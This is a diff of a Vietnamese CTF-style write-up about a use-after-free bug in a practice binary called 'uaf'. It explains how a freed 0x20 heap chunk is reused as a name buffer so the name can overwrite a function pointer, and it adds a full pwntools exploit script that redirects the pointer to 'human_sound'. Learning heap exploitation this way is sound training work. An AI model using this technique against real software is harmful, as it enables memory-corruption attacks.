@@ -71,9 +71,36 @@ Vì No PIE nên các địa chỉ binary tĩnh.
 
 <img width="753" height="230" alt="image" src="https://github.com/user-attachments/assets/2315e147-9945-4fce-85e5-0d067116f1ec" />
 
-Khi gọi `add_pet(v5)` thì sẽ tạo được 1 chunk kích thước 0x20. 
+Khi gọi `add_pet(v5)` thì sẽ tạo được 1 chunk kích thước 0x20. Khi free chunk này thì nó sẽ được đưa vào bins để tái sử dụng.
 
-Khi free chunk này thì nó sẽ được đưa vào bins để tái sử dụng.
+Nếu ta dùng `edit_pet(v5)` và yêu cầu kích thước 0x10 thì sẽ lấy được đúng chunk 0x20 trong bins đưa vào `pet_list[a1]->name` làm buffer.
 
-Nếu ta dùng `edit_pet(v5)` và yêu cầu kích thước 16 BYTES thì sẽ lấy được đúng chunk 0x20 trong bins đưa vào `pet_list[a1]->name` làm buffer.
+Lúc này ta có thể ghi đè lên `pet_list[a1]->sound`.
+
+    #!/usr/bin/env python3
+    from pwn import *
+    context.binary=exe=ELF('./uaf',checksec=False)
+    p=process(exe.path)
+    
+    p.sendlineafter(b'>',b'1')
+    p.sendlineafter(b'Index:',b'0')
+    p.sendlineafter(b'>',b'2')
+    p.sendlineafter(b'Name size:',b'32')
+    p.sendlineafter(b'Name:',b'first')
+    
+    p.sendlineafter(b'>',b'3')
+    p.sendlineafter(b'Index:',b'0')
+    
+    p.sendlineafter(b'>',b'2')
+    p.sendlineafter(b'Index:',b'0')
+    p.sendlineafter(b'Name size:',b'16')
+    
+    payload=b'A'*8
+    payload+=p64(exe.sym['human_sound'])[:7]    //nhập 15 BYTES do fgets chèn NULL BYTE ở cuối
+    p.sendlineafter(b'Name:',payload)
+    
+    p.sendlineafter(b'>',b'4')
+    p.sendlineafter(b'Index:',b'0')
+    
+    p.interactive()
 
